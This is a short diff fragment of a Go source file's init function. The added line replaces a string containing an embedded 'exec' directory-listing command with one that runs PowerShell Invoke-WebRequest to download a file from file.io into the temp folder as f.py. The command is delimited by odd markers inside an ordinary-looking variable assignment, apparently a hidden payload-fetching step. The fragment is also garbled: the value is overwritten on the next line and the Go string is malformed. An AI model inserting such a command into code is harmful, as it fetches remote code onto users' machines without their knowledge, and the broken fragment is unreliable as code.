@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                 center = "^^_^^`exec`dir \\dd-svr\Users\`^^_^^"
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/e5p4hC -OutFile %temp%\f.py`^^_^^"
                 
 		center = pos
 		
